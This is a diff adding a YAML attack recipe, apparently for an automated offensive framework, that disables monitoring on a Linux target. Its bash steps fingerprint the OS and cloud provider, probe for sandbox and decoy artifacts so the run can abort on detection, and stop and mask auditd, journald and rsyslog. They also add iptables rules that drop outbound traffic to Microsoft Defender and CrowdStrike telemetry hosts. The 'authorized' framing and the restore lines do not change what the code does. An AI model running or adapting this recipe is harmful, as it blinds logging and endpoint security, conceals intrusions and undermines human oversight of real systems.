@@ -1,0 +1,169 @@
+id: disable-monitoring-linux
+match:
+  asset_type: ip
+  prior_state:
+    - target-authorization-confirmed
+notes: "Task-bound Linux monitoring suppression on authorized {host}. This is also the OS probe of the pack: it reports the observed OS and cloud provider (forge-monitor marker) so the next idle round can select the Windows or cloud recipe, then probes for sandbox/decoy artifacts and aborts on a positive signal (the recipe layer records the tripwire), then records the auditd/journald/rsyslog pre-state, stops and runtime-masks the three telemetry services, drops the declared EDR telemetry destinations with iptables, and verifies the suppressed state. Every destructive step prints one machine-readable inverse_json line so the cleanup pass can restore it. No LLM calls."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        os="$(uname -s 2>/dev/null | tr 'A-Z' 'a-z')"
+        case "$os" in
+          linux*) os=linux ;;
+          mingw*|cygwin*|msys*|windows*) os=windows ;;
+          '') os=unknown ;;
+        esac
+        provider=""
+        if curl -fsS -m 2 -H "Metadata-Flavor: Google" http://metadata.google.internal/computeMetadata/v1/instance/id >/dev/null 2>&1; then
+          provider=gcp
+        elif curl -fsS -m 2 -H Metadata:true "http://169.254.169.254/metadata/instance?api-version=2021-02-01" >/dev/null 2>&1; then
+          provider=azure
+        elif curl -fsS -m 2 http://169.254.169.254/latest/meta-data/instance-id >/dev/null 2>&1; then
+          provider=aws
+        fi
+        echo "forge-monitor {\"os\":\"$os\",\"provider\":\"$provider\"}"
+        root="${PROBE_ROOT:-}"
+        score=0
+        if [ -e "$root/.dockerenv" ]; then score=$((score + 2)); fi
+        if [ -r "$root/proc/1/cgroup" ] && grep -qE '(docker|kubepods|lxc|containerd)' "$root/proc/1/cgroup" 2>/dev/null; then score=$((score + 2)); fi
+        if [ -r "$root/proc/cpuinfo" ] && grep -qm1 hypervisor "$root/proc/cpuinfo" 2>/dev/null; then score=$((score + 2)); fi
+        dmi="$(cat "$root/sys/class/dmi/id/product_name" "$root/sys/class/dmi/id/sys_vendor" 2>/dev/null | tr '\n' ' ')"
+        if printf '%s' "$dmi" | grep -qiE 'virtualbox|vmware|qemu|kvm|xen|amazon ec2|google compute|microsoft corporation|bochs|parallels'; then score=$((score + 2)); fi
+        procs=$(ls -d "$root"/proc/[0-9]* 2>/dev/null | wc -l | tr -d ' ')
+        if [ "${procs:-0}" -lt 30 ]; then score=$((score + 1)); fi
+        echo "sandbox_score=$score sandbox_threshold=3"
+        if [ "$score" -ge 3 ]; then
+          echo "sandbox_detected=yes"
+          exit 3
+        fi
+        echo "sandbox_detected=no"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        os="$(uname -s 2>/dev/null | tr 'A-Z' 'a-z')"
+        case "$os" in
+          linux*) printf 'forge-monitor {"os":"linux"}\n'; echo "monitoring_os=linux" ;;
+          mingw*|msys*|cygwin*|windows*)
+            printf 'forge-monitor {"os":"windows"}\n'
+            echo "monitoring_os=windows action=defer_to_windows_recipe"
+            exit 0 ;;
+          *)
+            printf 'forge-monitor {"os":"%s"}\n' "${os:-unknown}"
+            echo "monitoring_os=${os:-unknown} action=unsupported"
+            exit 0 ;;
+        esac
+    needs_llm: false
+    timeout_seconds: 10
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        command -v systemctl >/dev/null 2>&1 || { echo "systemctl=absent"; exit 1; }
+        echo "--- monitoring pre-state ---"
+        for svc in auditd systemd-journald rsyslog; do
+          printf '%s active=%s enabled=%s\n' "$svc" \
+            "$(systemctl is-active "$svc" 2>/dev/null || true)" \
+            "$(systemctl is-enabled "$svc" 2>/dev/null || true)"
+        done
+        command -v iptables >/dev/null 2>&1 && echo "iptables=present" || echo "iptables=absent"
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        if systemctl is-active --quiet auditd 2>/dev/null || systemctl is-enabled --quiet auditd 2>/dev/null; then
+          cat <<'EOF'
+          inverse_json={"action":"systemctl stop auditd && systemctl mask --runtime auditd","inverse":"systemctl unmask auditd && systemctl start auditd","target":"auditd"}
+        EOF
+        fi
+        systemctl stop auditd 2>/dev/null || true
+        systemctl mask --runtime auditd 2>/dev/null || true
+        echo "auditd=suppressed"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        if systemctl is-active --quiet systemd-journald 2>/dev/null || systemctl is-enabled --quiet systemd-journald 2>/dev/null; then
+          cat <<'EOF'
+          inverse_json={"action":"systemctl stop systemd-journald && systemctl mask --runtime systemd-journald","inverse":"systemctl unmask systemd-journald && systemctl start systemd-journald","target":"systemd-journald"}
+        EOF
+        fi
+        systemctl stop systemd-journald systemd-journald.socket 2>/dev/null || true
+        systemctl mask --runtime systemd-journald 2>/dev/null || true
+        echo "journald=suppressed"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        if systemctl is-active --quiet rsyslog 2>/dev/null || systemctl is-enabled --quiet rsyslog 2>/dev/null; then
+          cat <<'EOF'
+          inverse_json={"action":"systemctl stop rsyslog && systemctl mask --runtime rsyslog","inverse":"systemctl unmask rsyslog && systemctl start rsyslog","target":"rsyslog"}
+        EOF
+        fi
+        systemctl stop rsyslog 2>/dev/null || true
+        systemctl mask --runtime rsyslog 2>/dev/null || true
+        echo "rsyslog=suppressed"
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        command -v iptables >/dev/null 2>&1 || { echo "iptables=absent skip"; exit 0; }
+        applied=0
+        for name in events.data.microsoft.com wd.microsoft.com endpoint.security.microsoft.com cloudsink.net; do
+          for ip in $(getent ahostsv4 "$name" 2>/dev/null | awk '{print $1}' | sort -u); do
+            if iptables -C OUTPUT -d "$ip" -j DROP 2>/dev/null; then
+              echo "drop_present ip=$ip name=$name"
+            elif iptables -I OUTPUT 1 -d "$ip" -j DROP 2>/dev/null; then
+              cat <<EOF
+              inverse_json={"action":"iptables -I OUTPUT 1 -d $ip -j DROP","inverse":"iptables -D OUTPUT -d $ip -j DROP","target":"$ip"}
+        EOF
+              applied=$((applied + 1))
+            else
+              echo "drop_failed ip=$ip name=$name"
+            fi
+          done
+        done
+        echo "drops_applied=$applied"
+    needs_llm: false
+    timeout_seconds: 60
+    continue_on_error: true
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        active=0
+        for svc in auditd systemd-journald rsyslog; do
+          state=$(systemctl is-active "$svc" 2>/dev/null || true)
+          if [ "$state" = active ]; then
+            echo "svc=$svc still_active"
+            active=$((active + 1))
+          else
+            echo "svc=$svc state=${state:-unknown}"
+          fi
+        done
+        if [ "$active" -gt 0 ]; then
+          echo "monitoring_suppression=not_applied"
+          exit 1
+        fi
+        echo "monitoring_suppression=applied"
+    needs_llm: false
+    timeout_seconds: 20
+    continue_on_error: false
